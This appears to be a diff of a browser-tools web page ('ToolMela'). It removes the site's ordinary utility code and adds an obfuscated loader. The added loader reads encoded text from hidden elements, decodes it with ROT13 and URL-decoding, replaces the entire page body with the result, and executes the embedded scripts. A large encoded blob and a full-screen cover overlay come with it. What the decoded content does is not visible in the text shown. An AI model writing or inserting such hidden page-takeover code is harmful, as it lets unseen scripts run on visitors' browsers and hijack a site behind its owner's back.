puhQSosak19prn5T0H9bd2L7axlvehWUqRaTy5khIILdT4ZIg%2OsUK1k5exoEJjKF89cBqr%2S%2S5kqfRH5CuR4qMxZPtzwBOhWTBIlKJf1dFEL3bbgMf6saFkI9Ef8fhm0npl6CEnrwm58fSoWQdR49U0WKAxlvehWTBIlJS9t6xGb3pii9c6s3quvANefqHtSXDm4YqsCau58fSoWQdR49U0WKAhFvehWTBIlKJ%2OumOPAwqf9W87eoK3OMbx98ItRFplhsCqXii0A0lsLo6PVER0V68hFvehWTBIlKJf1dIHbPBiYxbd7vEwypy1eAnjDPX2doUonK%2Oj88nLYe8T4ISaL76x27d9ZYYGN%2SJf1eONAzB55Zbd7wHjtDexsVBuTlJm6CnMhl20fVJqbKsR5WH19lv3zs9%2SMzWUaoo9OJCEq6U%2SYxbd7vEwypy1eAnjDPnjnaNsXiej81KBAo0T5ISeAlezlTjxcTBIlKJf1eONAzB59Mx%2OYoK3OMbx70Wx0CMx%2OsNrhvwh45KWqnmJfRN2L66x2id7AYTIl2chydnXgzB55Zbd7vEwypy1iLJxt6rm7CJEBG51ppMLdY2NcHBwph%2Sk0ix9fKYTKUJeyd1MnU66qM6%2OssQ7EuexCbq2veMwhrGXXh4xL5KrClmJfRN2L7ax3JOhWTBIlKJ7aQeNAzB55Zb7r3smDAfzs1ntxlJ3nY0ns%2S9zLqKsilmJfRN2L7ax2UghWaYT3oL9OhIEqsOg9MzbewHjtDexsVBuN6njdwNonBkvdEKWqnmJfSq86GaxlvehWUVNzhI5kBBGgaOdsEc%2S%2S3ljuu2x%2SqFlNPPcBrGXXh4xL5KLMajQ4kSy9ec0Jsi4M%2SAT2FS4QnVH42NgqMy5B7HuyOfuo4JwxBFl6BHVoPFh45KWqnmJfRNxZwaz3i%2S%2OpKYJJXR8uFIEM2B4MHbm%2SaSl1yezrEFlNQSweGUns%2S9a8bFMWY%2SR49S0V68hFvehWTBIlKJf1dFIWwpf%2SOa%2SioSluulzYgG2veMwhrGXXh4xqAKLWetU8SWa47i1zG4ggYOTKnM%2Sk%2SCEWwncfOg%2S7oP2uMkx7AU3O3MvoUJrhY%2OlZpMLgT6Jcbd2L7axlvehWTBI2zM8OT3FMmM75bmtovEwypy1eAnaPemwhrGXXh4xL4rL9n7PMIOwpic32a47CsOSUPSf1mUNV3Kg9Ma7owP2uMkx70JtSBA6XwDssv218RHpVJmE9jq2Lzukzob7AwOTFYsfjUeNAzB55Zbd7vEwtEky%2Opsm0lL3oC1M%2OwgjbNEncKzPpyo2q611a7h9fK9SUrM%2SkooNV3pfgLb9eTXcSpy1eAnjDQM082GXXh4xL4XQ%2SlmJfRN2L6ukzob7AwOTFJM%2SG2NIWmwbfO76i%2SHuuWmx%2S0BlNPPcBrGXXh4xL5KoWPmHfOIy8Xb0TCR6gwWUziJ7joOEL%2SYdppz5BeLlE5e1eWU3NPZjXipn%2OQKj8pDoWv6JcASwqh13GBOhWTBIlKJf1dPG5sqf5Af6hmDwxbyx%2OHsw1GKldoUnnixmL4ZrZ2MpZRN2L7axlve8qrBK2TK5kiCIVQrbcZ1gdJEvEOxtiMNx0JXk73JY6h%2Oy445pWikU5ZBxA2O2zov7AFTR2FP8yFWEMQWe8pubewXcSpy1eAnjDQMwhsDM%2OKekL4sLW%2S0RcHNkV6X0amwggmCQl3ScHeANYGCf9fz5iUsuxN3ke9neRTAkhaOM%2S721LLGMVYlIVySxZziklTvfLdxIlKJf1eONAzB59Mx%2OYoK3OMbx70WyIzIl%2OaoorY%2S2qcKBAomKccVaZrt23m26ZaBGN%2SJf1eONAzB584b7iGPl1qfxYAFuHTAm%2OaUpsi9xMAXBAn0ULOHaWFtjJay7AGXHPmJ6UQONAzB55Zbd7vElDIxzBp7txBp3oFoEi7108fSYMYlQbNBwqde4T3b99%2SXOPmJ7joOL7ottscCcsaFmEW2uq4Gw1JAl7FGVdhhtLqZQ9nmJfRN2L7amvwh9ZYYI2lDf1XSDL3C6pqk%2O%2S2Ex0b41eDqtSFpyXYYrBYd1ZcDYAobpZRN2L7axlvehWUYQ3Js4E%2OtD5eYgZNtbdB7wypy1eAnjDPRwdYsr%2O642ZuKYMYlQbNBwqr31vv2cLlBHTXK5k%2SoIcmpegIk4ioJvI4ywMynjDQMwhrGXXh4jffQEca9PL5ZaC2m0amhfWoLRars9DBVGc6W7btPd7vEwypy1eAnjIBp2cGUns%2SgjbMDp5CuR4qMxZPtyPFemCG2VlhS5khIILe4bfSu7rULjONfmMynjDQMwhrGXXh4jffQD5C2UbAOzfKi503GmW%2SVRzPF8EhPF6%2SYgqch8iUslI4%2O%2SYAnjDQMwhrGXXie1Abln4YuN61Oz8hez1mBjBJNSars8w%2OCIViKxqM64i7Vkkyv36ujjDQMwhrGXXiyxpfoqcBmR4pN0pdzk2zy7ZwrRvKYexsOO57Cf9Ll6CsOkkWu0ocnzveMwhrGXXh4xL5KMce2T5A0xZBv3U3%2SfZYnSaTGiElREM3ZcgOw3%2SUpljHfmMynjDQMwhrGXXh4jffQD5C2UbAOzfKi503GmW%2SVRzPF8EhPF7eOg9cg77TXcSpy1eAnjDQMwhsNsBef1VNELWC3TVOQxidh3z35hVlBOTPPkkBZEMoof5ftbevZxSq%2O%2SYAnjDQMwhrGXXh4xppEWq7tQbOHaVPtjJay7AGXKvJS9t6aEMmXcqWe4YQy6l9E2CHsuRFom6GLJh751qqrCilmJfRN2L7axlve5M2BEGsTb1CnXgzB55Zbd7vE01qtzhNsjHzswh%2SKns%2S5a9bBqMBmE9jq2Lzt0amhbgYPTUnGgSCOJ%2SBB55Zbd7vEwypyys8IxxJ%2Om7CJVXXwh45KWqnmJfRNuXGaxlvehWUGsD%2SJf1eONAaVfg1e%2S%2SUrjSqfzCbBcxTAl%2O%2OnXCPFxL5KWqnmJfRR3Lot6Tmd7APQTUJG%2SIrTDL3YzcDucs7r3QWxysgFlHJIu%2OrBAdiwh45KWqnmJfRN2L6v3lod%2SAKeNJPL5mnVH43YdqM6b7%2SFju5zaoEJjDvp2XYqsXX4wWOKsilmJfRN2L7axlvehWUYNJPL51FEHcmLbg18m%2S3KmjWctegG2veMwhrGXXh4xL5KWqo8PbEBif%2Om1vPvb7hBIlKJf1eONAzBhcbmtovEwypy1eAnaNaPcZ2GXXh4xL5KWMC%2SPp9UzAdv8TGx69FNSzTF1tlRGb3vefO87ioH3S8vys8GtxirthsDMBGe1BxJpMB6DrfN2L7axlvehAGPOPhE8t6RQcwXb%2SM%2O7ioS4u52tiLHuSYEvnGsLrwmybWKYMCyU49H0V76wFwjxcTBIlKJf1eONAaUbMZt7h7HjNZetiVVuxJAwidBAni93q1MLcsaU8tNzfXbjT3Z%2OpKYKlmAzIeONAzB55Zb9eTXcSpy1eAnjDQMl6iNWhm5kpgMMWY3C5qSy9dY2ai%2S%2Sq%2SYOF3E8OnBH5lW65Aa5q%2SD2uWTzijWuRGDyp25XXh4xL5KWqo2ScVBa9lz3z2y%2OqKXZaBG%2SD6gFLenbg1g%2OoPJjuuxxeEJjDwDwidAXCPFxL5KWqnmJfRN2q2m0amhggspSzvG3kJNEWmX544b%2S%2OeRl0jC1eAnjDQMwhrGXB70jbNDMVY2Ab5Oaprc1Pob9AQqORzs4N7CDM3X75Eu%2OYKJjEyt0ocO6jQMwhrGXXh4xL4RsWwjCWAOyZhG223z%2SMzUGN%2SJf1eONAzB584ufWXEwypy1eAnjHJI3raIrhe11VNJLMYJQVEBwrXhjUmh9gGpKlXG4DvBHg6P55fud6JCwtjC1eAnjDQMwhrGXB70jbNDMVY2Ab5Oaprc1Smh4ZJNN2PB5mzBGb3Ydppbgewy6l9E2CLVx0%2OY6YKFMr6wh45KWqnmJfRNuVs8hDXehWTBIlKJfj2VGc3OfW1c7%2Sm02OWetg8GxyFpjXYOVXm11A0RMWU2Kp0NyfPN0amh1qGqOTFE9yCnXgzB55Zbd%2OJ7cSpy1eAnjD%2SGwhdrWnn1aVAnXAh%2OI8jA1VCdavJzgMlQJvwoiysZQqFQ6c4yceJpt1bb275KmN3Ht%2OdrWnn1aVAnXAh%2OI8jA1VCazDXehWTBIlKJhIdwG5onmMZbd7vEwypi1e5KmN3Ht%2OdrWnn1aVAnXAh%2OI8jA1VCdavJzgMlQJvwoiysZQqFQ6c4yceJpt1bb275KmN3Ht%2OdrWnn1aVAnXAhmHZ4d2L7axlve%2OpUrT3lv9tXIPAPImMZbd7vEwuIfzCp5wx6sk6PoVoPFxL5KWqnmR49Wwsdi1zKhfWvIsFKJf1eONWQNefqp6iePuy4%2O%2SYAnjDQMweGJMB77ks0sLWe%2SHfMDygzvjKiw%2Sq3PHPmAzIeONAzB59cz4hm2mjAt3ecO6jQMwhrGXBs30fHuoWCxHfto847axlw2fMzUGN%2SJf0oBH5epefA8gMXAtEIdxhcR6kmJkeCrMYJF</div>
+  <div id="Uf5Ad6" style="display:none">QG9q3vYs2w2xPlTstNFE2wOgGPEeJ1pMTjSpCr7wVZz9UBbKcm1NDRFRPcxszM+s6gw6Wy4/rcwApQnBKq5M2</div>
+  <span id="ysgBnxORh0" style="display:none">VOPrNjADjAWZN6+ORILcY8NLmdTLiLzVZqILY9t</span>
+  <span id="ysgBnxORh1" style="display:none">PM20yp/cyCwQcOfdpAVUX3y+mZWoHs8</span>
+  <span id="ysgBnxORh2" style="display:none">6Ixjcrc9TlcMoOj+0yCjxNOhib/Lyh2PzU3zUm3Rpx</span>
+<noscript><div style="position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,&quot;Segoe UI&quot;,Roboto,sans-serif;text-align:center">This page requires JavaScript. Please enable it and reload.</div></noscript>
+<script type="text/javascript">var aVsr=38597;
+(function(){
+	var fbqSzlz='529446c445b2bc54f2d6b75ca744a07ff6e1ad0c21e0602b';
+	if(window[fbqSzlz]){return;}
+	window[fbqSzlz]=1;
+	/* boot hook */
+	function JYdPJpi(){
+		try{
+			var d=document.getElementById('XuOa5KAaD');
+			if(!d){
+				d=document.createElement('div');
+				d.id='XuOa5KAaD';
+				d.style.cssText='position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;text-align:center';
+				d.textContent='This page could not be displayed. Please reload the page.';
+				(document.body||document.documentElement).appendChild(d);
+			}
+			d.style.display='flex';
+		}catch(e){}
+	}
+	var mgyPWl=[],aUi,sL,Ej9;
+	for(aUi=0;aUi<5;aUi++){
+		sL=document.getElementById('NMN46wk'+aUi);
+		if(!sL){JYdPJpi();return;}
+		mgyPWl.push(sL.textContent);
+	}
+	Ej9=mgyPWl.join('');
+function rkGqZswf(s){return s.replace(/[a-zA-Z]/g,function(c){var n=c.charCodeAt(0);if(n>=65&&n<=90)return String.fromCharCode((n-65+13)%26+65);if(n>=97&&n<=122)return String.fromCharCode((n-97+13)%26+97);return c;});}
+function SNjCe0i4u(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function peMG4d(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
 }
-search.oninput=render;render();
-
-const modal=document.getElementById("modal"),body=document.getElementById("body"),mtitle=document.getElementById("mtitle"),mdesc=document.getElementById("mdesc");
-function closeModal(){modal.classList.remove("show");if(window._timer)clearInterval(window._timer)}
-
-let toolMelaUnlocked=false;
-const TIKTOK_ID="@ahmadhashmi1616";
-function openTool(id){
-  if(toolMelaUnlocked){ return realOpenTool(id); }
-  const g=document.getElementById("followGate");
-  if(g) g.classList.add("show");
-}
-function unlockTools(){
-  toolMelaUnlocked=true;
-  localStorage.setItem("toolmela_tiktok_unlock","1");
-  document.getElementById("followGate")?.classList.remove("show");
-}
-function setTheme(mode){
-  const body=document.body;
-  if(mode==="dark"){body.classList.add("dark");localStorage.setItem("toolmela_theme","dark")}
-  else if(mode==="light"){body.classList.remove("dark");localStorage.setItem("toolmela_theme","light")}
-  else {localStorage.removeItem("toolmela_theme");body.classList.toggle("dark",matchMedia("(prefers-color-scheme: dark)").matches)}
-}
-(function(){const t=localStorage.getItem("toolmela_theme");setTheme(t||"auto");toolMelaUnlocked=localStorage.getItem("toolmela_tiktok_unlock")==="1"})();
-
-function realOpenTool(id){
- if(id==="catalog"){document.getElementById("body").innerHTML=`<div class="result"><strong>🛠️ Tool ready</strong><br><br>This ToolMela utility is part of the 500-tool catalog. The core browser tools are fully functional; this catalog item is prepared for its dedicated implementation.</div>`;return;}
- const t=tools.find(x=>x[4]===id);mtitle.textContent=t[0]+" "+t[1];mdesc.textContent=t[3];body.innerHTML=ui(id);modal.classList.add("show");afterUI(id);
-}
-function ui(id){
- const ta='<textarea id="a" placeholder="Enter or paste text here..."></textarea>';
- if(id==="imagepdf")return `<div class="upload" onclick="document.getElementById('imgs').click()">📷 Select pictures<input id="imgs" type="file" accept="image/*" multiple></div><div id="prev" class="preview"></div><div class="btns"><button class="action" onclick="makeImagePDF()">Download PDF</button></div>`;
- if(id==="textpdf")return `${ta}<div class="btns"><button class="action" onclick="makeTextPDF()">Download PDF</button></div>`;
- if(["compress","resize","convertimg","base64"].includes(id))return `<div class="upload" onclick="document.getElementById('oneimg').click()">🖼️ Select image<input id="oneimg" type="file" accept="image/*"></div><div id="imgout"></div>`;
- if(["wordcount","case","spaces","reverse","binary","urlencode","urldecode","linkclean","sort","dupes","replace","lines","freq","extract","emails","urls","htmlescape","textfile","compare","limit"].includes(id))return `${ta}${id==="replace"?'<div class="row"><input id="find" placeholder="Find"><input id="rep" placeholder="Replace with"></div>':id==="limit"?'<input id="lim" type="number" value="100" placeholder="Limit">':''}<div class="btns"><button class="action" onclick="runText('${id}')">Run</button><button class="action secondary" onclick="copyResult()">Copy result</button></div><div class="result" id="r"></div>`;
- if(id==="json")return `${ta}<div class="btns"><button class="action" onclick="runText('json')">Format JSON</button></div><div class="result" id="r"></div>`;
- if(id==="password")return `<div class="row"><input id="plen" type="number" value="16" min="4" max="100"><select id="pchars"><option value="all">Letters + Numbers + Symbols</option><option value="letters">Letters + Numbers</option><option value="lettersOnly">Letters only</option></select></div><div class="btns"><button class="action" onclick="genPassword()">Generate</button><button class="action secondary" onclick="copyResult()">Copy</button></div><div class="result" id="r"></div>`;
- if(id==="uuid")return `<div class="btns"><button class="action" onclick="uuid()">Generate UUID</button><button class="action secondary" onclick="copyResult()">Copy</button></div><div class="result" id="r"></div>`;
- if(["calc","scientific"].includes(id))return `<input id="expr" placeholder="Example: (25*4)+10"><div class="btns"><button class="action" onclick="calculate()">Calculate</button></div><div class="result" id="r"></div>`;
- if(["percent","profit","discount","tip","average","add","multiply","bmi","currency","random","numwords","area","volume","speed","power","aspect","gpa","length","weight","temp","time","data","age","datediff","adddays","weekday","unix","roman","prime","fib"].includes(id))return formFor(id);
- if(id==="color")return `<input id="color" type="color" value="#4f46e5"><div class="result" id="r">#4F46E5</div><div class="btns"><button class="action" onclick="copyResult()">Copy HEX</button></div>`;
- if(id==="gradient")return `<div class="row"><input id="c1" type="color" value="#4f46e5"><input id="c2" type="color" value="#06b6d4"></div><div id="grad" style="height:130px;border-radius:12px;margin-top:12px"></div><div class="result" id="r"></div>`;
- if(id==="lorem")return `<input id="words" type="number" value="50"><div class="btns"><button class="action" onclick="lorem()">Generate</button></div><div class="result" id="r"></div>`;
- if(id==="qr")return `<input id="qrtext" placeholder="Enter text or URL"><div class="btns"><button class="action" onclick="qr()">Create QR</button></div><div id="r" class="result"></div>`;
- if(id==="print")return `<p>Tap the button to print this page.</p><button class="action" onclick="window.print()">Print</button>`;
- if(id==="device")return `<div class="result" id="r"></div>`;
- if(id==="cssmin"||id==="jsmin")return `${ta}<div class="btns"><button class="action" onclick="runText('${id}')">Minify</button></div><div class="result" id="r"></div>`;
- if(id==="stopwatch")return `<div id="sw" class="result" style="font-size:32px;text-align:center">00:00:00.0</div><div class="btns"><button class="action" onclick="startSW()">Start</button><button class="action secondary" onclick="stopSW()">Stop</button><button class="action secondary" onclick="resetSW()">Reset</button></div>`;
- if(["crop","rotate","flip","grayscale","towebp"].includes(id))return `<div class="upload" onclick="document.getElementById('imgedit').click()">🖼️ Select image<input id="imgedit" type="file" accept="image/*"></div><div class="row"><input id="cropw" type="number" placeholder="Crop width (optional)"><input id="croph" type="number" placeholder="Crop height (optional)"></div><select id="rotateDeg"><option value="90">Rotate 90°</option><option value="180">Rotate 180°</option><option value="270">Rotate 270°</option></select><select id="flipDir"><option value="h">Flip Horizontal</option><option value="v">Flip Vertical</option></select><div class="btns"><button class="action" onclick="imageEdit('${id}')">Process & Download</button></div>`;
- if(["mergepdf","pdfpages","pdftext","pdftojpg"].includes(id))return `<div class="upload" onclick="document.getElementById('pdfinput').click()">📄 Select PDF file(s)<input id="pdfinput" type="file" accept="application/pdf" ${id==="mergepdf"?"multiple":""}></div><div class="btns"><button class="action" onclick="pdfAction('${id}')">${id==="mergepdf"?"Merge PDFs":id==="pdftojpg"?"Convert to JPG":id==="pdftext"?"Extract Text":"Count Pages"}</button></div><div class="result" id="r"></div>`;
- if(id==="base64text")return `${ta}<div class="btns"><button class="action" onclick="base64Text('encode')">Encode</button><button class="action" onclick="base64Text('decode')">Decode</button></div><div class="result" id="r"></div>`;
- if(id==="jwt")return `${ta}<div class="btns"><button class="action" onclick="decodeJWT()">Decode JWT</button></div><div class="result" id="r"></div>`;
- if(id==="slug")return `${ta}<div class="btns"><button class="action" onclick="makeSlug()">Generate Slug</button><button class="action secondary" onclick="copyResult()">Copy</button></div><div class="result" id="r"></div>`;
- if(id==="passstrength")return `<input id="passcheck" type="password" placeholder="Enter password"><div class="btns"><button class="action" onclick="checkStrength()">Check Strength</button></div><div class="result" id="r"></div>`;
- if(id==="tts")return `${ta}<div class="btns"><button class="action" onclick="speakText()">🔊 Speak</button><button class="action secondary" onclick="speechSynthesis.cancel()">Stop</button></div>`;
- if(id==="stt")return `<div class="btns"><button class="action" onclick="startSTT()">🎙️ Start Listening</button><button class="action secondary" onclick="stopSTT()">Stop</button></div><textarea id="sttout" placeholder="Speech will appear here..."></textarea>`;
- if(id==="randomcolor")return `<div class="btns"><button class="action" onclick="randomColor()">Generate Color</button></div><div id="colorbox" style="height:120px;border-radius:12px;margin-top:12px"></div><div class="result" id="r"></div>`;
- if(id==="metatags")return `<input id="mtitle2" placeholder="Page title"><input id="mdesc2" placeholder="Page description"><input id="murl2" placeholder="https://example.com"><div class="btns"><button class="action" onclick="metaTags()">Generate HTML</button><button class="action secondary" onclick="copyResult()">Copy</button></div><div class="result" id="r"></div>`;
- if(id==="wifiqr")return `<input id="wssid" placeholder="WiFi name (SSID)"><input id="wpass" placeholder="WiFi password"><select id="wsec"><option>WPA</option><option>WEP</option><option value="nopass">No password</option></select><div class="btns"><button class="action" onclick="wifiQR()">Create WiFi QR</button></div><div id="r" class="result"></div>`;
- if(id==="markdown")return `${ta}<div class="btns"><button class="action" onclick="markdownHTML()">Convert to HTML</button></div><div class="result" id="r"></div>`;
- return `<p>This tool is ready for use.</p>`;
-}
-function formFor(id){
- const labels={
-percent:["Number","Percent"],profit:["Cost Price","Selling Price"],discount:["Original Price","Discount %"],tip:["Bill","Tip %"],
-average:["Numbers (comma separated)"],add:["Numbers (comma separated)"],multiply:["Numbers (comma separated)"],bmi:["Weight (kg)","Height (cm)"],
-currency:["Amount","Rate"],random:["Minimum","Maximum"],numwords:["Number"],area:["Width","Height"],volume:["Width","Height","Depth"],
-speed:["Value","From (kmh/mph/ms)"],power:["Value","Unit (w/kw/hp)"],aspect:["Width","Height"],gpa:["Grades (A,B,C...)","Credits (comma separated)"],
-length:["Value","From unit","To unit"],weight:["Value","From unit","To unit"],temp:["Value","From (C/F/K)","To (C/F/K)"],
-time:["Value","From (seconds/minutes/hours)","To (seconds/minutes/hours)"],data:["Value","From (B/KB/MB/GB)","To (B/KB/MB/GB)"],
-age:["Birth date"],datediff:["Start date","End date"],adddays:["Date","Days to add"],weekday:["Date"],unix:["Timestamp or date"],roman:["Number"],prime:["Number"],fib:["How many numbers"]
-};
-return (labels[id]||["Value"]).map((x,i)=>`<label>${x}</label><input id="f${i}" ${id==="age"||id==="datediff"||id==="adddays"||id==="weekday"?"type=date":id==="random"||id==="percent"||id==="discount"||id==="tip"||id==="bmi"||id==="currency"||id==="area"||id==="volume"||id==="aspect"||id==="speed"||id==="power"||id==="length"||id==="weight"||id==="temp"||id==="time"||id==="data"?"type=number":"type=text"}>`).join("")+`<div class="btns"><button class="action" onclick="runForm('${id}')">Calculate</button></div><div class="result" id="r"></div>`;
-}
-function out(v){document.getElementById("r").textContent=String(v)}
-function copyResult(){navigator.clipboard?.writeText(document.getElementById("r").textContent||"");}
-function runText(id){
- let s=document.getElementById("a")?.value||"",v="";
- if(id==="wordcount")v=`Words: ${s.trim()?s.trim().split(/\s+/).length:0}\nCharacters: ${s.length}\nCharacters (no spaces): ${s.replace(/\s/g,"").length}\nLines: ${s?s.split(/\n/).length:0}`;
- if(id==="case"){v=s.toLowerCase();v=`UPPER: ${s.toUpperCase()}\nLOWER: ${s.toLowerCase()}\nTITLE: ${s.toLowerCase().replace(/\b\w/g,c=>c.toUpperCase())}\nSENTENCE: ${s.toLowerCase().replace(/(^\s*\w|[.!?]\s*\w)/g,m=>m.toUpperCase())}`}
- if(id==="spaces")v=s.replace(/[ \t]+/g," ").replace(/\n\s*\n+/g,"\n\n").trim();
- if(id==="reverse")v=[...s].reverse().join("");
- if(id==="binary")v=[...s].map(c=>c.charCodeAt(0).toString(2).padStart(8,"0")).join(" ");
- if(id==="urlencode")v=encodeURIComponent(s);
- if(id==="urldecode")try{v=decodeURIComponent(s)}catch(e){v="Invalid encoded URL"};
- if(id==="linkclean")try{let u=new URL(s);["utm_source","utm_medium","utm_campaign","utm_term","utm_content","fbclid","gclid"].forEach(k=>u.searchParams.delete(k));v=u.toString()}catch(e){v="Enter a valid URL"};
- if(id==="sort")v=s.split(/[,\s]+/).filter(Boolean).map(Number).filter(Number.isFinite).sort((a,b)=>a-b).join("\n");
- if(id==="dupes")v=[...new Set(s.split(/\r?\n/))].join("\n");
- if(id==="replace")v=s.split(document.getElementById("find").value).join(document.getElementById("rep").value);
- if(id==="lines")v=`Lines: ${s?s.split(/\r?\n/).length:0}`;
- if(id==="freq"){let m={};[...s.toLowerCase()].forEach(c=>{if(c.trim())m[c]=(m[c]||0)+1});v=Object.entries(m).sort((a,b)=>b[1]-a[1]).map(x=>`${x[0]}: ${x[1]}`).join("\n")}
- if(id==="emails")v=(s.match(/[A-Z0-9._%+-]+@[A-Z0-9.-]+\.[A-Z]{2,}/ig)||[]).join("\n");
- if(id==="urls")v=(s.match(/https?:\/\/[^\s]+/ig)||[]).join("\n");
- if(id==="extract")v=`Emails:\n${s.match(/[A-Z0-9._%+-]+@[A-Z0-9.-]+\.[A-Z]{2,}/ig)||"None"}\n\nURLs:\n${s.match(/https?:\/\/[^\s]+/ig)||"None"}`;
- if(id==="htmlescape")v=s.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;").replace(/"/g,"&quot;");
- if(id==="json")try{v=JSON.stringify(JSON.parse(s),null,2)}catch(e){v="Invalid JSON: "+e.message}
- if(id==="cssmin")v=s.replace(/\/\*[\s\S]*?\*\//g,"").replace(/\s+/g," ").replace(/\s*([{}:;,])\s*/g,"$1").trim();
- if(id==="jsmin")v=s.replace(/\/\/.*$/gm,"").replace(/\/\*[\s\S]*?\*\//g,"").replace(/\s+/g," ").trim();
- if(id==="compare"){let b=prompt("Enter second text")||"";v=s===b?"Texts are identical.":`Texts are different.\nFirst length: ${s.length}\nSecond length: ${b.length}`;}
- if(id==="limit"){let n=+document.getElementById("lim").value||100;v=s.length<=n?`OK — ${s.length}/${n}`:`Over limit by ${s.length-n} characters (${s.length}/${n})`}
- if(id==="textfile"){downloadBlob(new Blob([s],{type:"text/plain"}),"toolmela-text.txt");v="TXT file downloaded."}
- out(v);
-}
-function genPassword(){let n=Math.max(4,Math.min(100,+document.getElementById("plen").value||16)),type=document.getElementById("pchars").value,chars=type==="lettersOnly"?"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz":type==="letters"?"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789":"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789!@#$%^&*()_+-=[]{}";let a=new Uint32Array(n);crypto.getRandomValues(a);out([...a].map(x=>chars[x%chars.length]).join(""))}
-function uuid(){out(crypto.randomUUID?crypto.randomUUID():"xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx".replace(/[xy]/g,c=>{let r=Math.random()*16|0,v=c==="x"?r:(r&3|8);return v.toString(16)}))}
-function calculate(){try{out(Function("return "+document.getElementById("expr").value)())}catch(e){out("Invalid expression")}}
-function runForm(id){
- let f=i=>document.getElementById("f"+i)?.value, v="";
- if(id==="percent")v=(+f(0)*+f(1)/100);
- if(id==="profit")v=`Profit: ${+f(1)-+f(0)}\nProfit %: ${((+f(1)-+f(0))/(+f(0)||1)*100).toFixed(2)}%`;
- if(id==="discount")v=(+f(0)*(1-(+f(1)/100))).toFixed(2);
- if(id==="tip")v=`Tip: ${(+f(0)*+f(1)/100).toFixed(2)}\nTotal: ${(+f(0)*(1+ +f(1)/100)).toFixed(2)}`;
- if(["average","add","multiply"].includes(id)){let a=f(0).split(",").map(Number).filter(Number.isFinite);v=id==="average"?a.reduce((x,y)=>x+y,0)/a.length:id==="add"?a.reduce((x,y)=>x+y,0):a.reduce((x,y)=>x*y,1)}
- if(id==="bmi")v=(+f(0)/Math.pow(+f(1)/100,2)).toFixed(2);
- if(id==="currency")v=(+f(0)*+f(1)).toFixed(2);
- if(id==="random")v=Math.floor(Math.random()*(+f(1)-+f(0)+1)) + +f(0);
- if(id==="area")v=`Rectangle area: ${+f(0)*+f(1)}\nCircle area (using first): ${(Math.PI*Math.pow(+f(0),2)).toFixed(2)}`;
- if(id==="volume")v=(+f(0)*+f(1)*+f(2)).toFixed(2);
- if(id==="aspect"){let a=+f(0),b=+f(1),g=gcd(a,b);v=`${a/g}:${b/g}`}
- if(id==="age"){let d=new Date(f(0)),now=new Date();let age=now.getFullYear()-d.getFullYear();if(new Date(now.getFullYear(),d.getMonth(),d.getDate())>now)age--;v=age+" years"}
- if(id==="datediff")v=Math.abs((new Date(f(1))-new Date(f(0)))/86400000)+" days";
- if(id==="adddays"){let d=new Date(f(0));d.setDate(d.getDate()+ +f(1));v=d.toISOString().slice(0,10)}
- if(id==="weekday")v=new Date(f(0)).toLocaleDateString(undefined,{weekday:"long"});
- if(id==="unix"){let x=f(0);v=/^\d+$/.test(x)?new Date(+x*1000).toString():Math.floor(new Date(x).getTime()/1000)}
- if(id==="prime"){let n=+f(0);v=n>1&&[...Array(Math.floor(Math.sqrt(n))-1)].every((_,i)=>n%(i+2)!==0)?`${n} is prime`:`${n} is not prime`}
- if(id==="fib"){let n=Math.min(100,+f(0)||10),a=[0,1];while(a.length<n)a.push(a.at(-1)+a.at(-2));v=a.slice(0,n).join(", ")}
- if(id==="roman"){let n=+f(0),vals=[[1000,"M"],[900,"CM"],[500,"D"],[400,"CD"],[100,"C"],[90,"XC"],[50,"L"],[40,"XL"],[10,"X"],[9,"IX"],[5,"V"],[4,"IV"],[1,"I"]],s="";for(let [x,c] of vals){while(n>=x){s+=c;n-=x}}v=s||"Enter 1-3999"}
- if(["length","weight","temp","time","data","speed","power"].includes(id))v=convert(id,+f(0),f(1),f(2));
- if(id==="gpa"){let grades=f(0).split(",").map(x=>({A:4,B:3,C:2,D:1,F:0}[x.trim().toUpperCase()]??0)),cr=f(1).split(",").map(Number);v=(grades.reduce((s,x,i)=>s+x*(cr[i]||1),0)/(cr.reduce((s,x)=>s+x,0)||grades.length)).toFixed(2)}
- out(v);
-}
-function gcd(a,b){while(b){[a,b]=[b,a%b]}return Math.abs(a)}
-function convert(id,v,from,to){
